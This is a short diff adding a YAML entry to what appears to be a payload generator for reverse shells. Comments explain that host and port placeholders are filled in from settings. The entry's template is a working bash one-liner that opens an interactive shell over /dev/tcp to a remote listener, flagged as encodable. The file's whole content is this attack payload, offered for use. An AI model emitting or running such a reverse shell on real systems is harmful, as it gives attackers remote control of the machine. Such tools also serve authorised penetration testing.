@@ -1,0 +1,8 @@
+# Each entry becomes a payload in the generator.
+# {{lhost}} and {{lport}} are filled in from your settings.
+- id: example-reverse
+  group: reverse
+  label: Example reverse shell
+  platform: linux
+  template: "bash -i >& /dev/tcp/{{lhost}}/{{lport}} 0>&1"
+  encodable: true
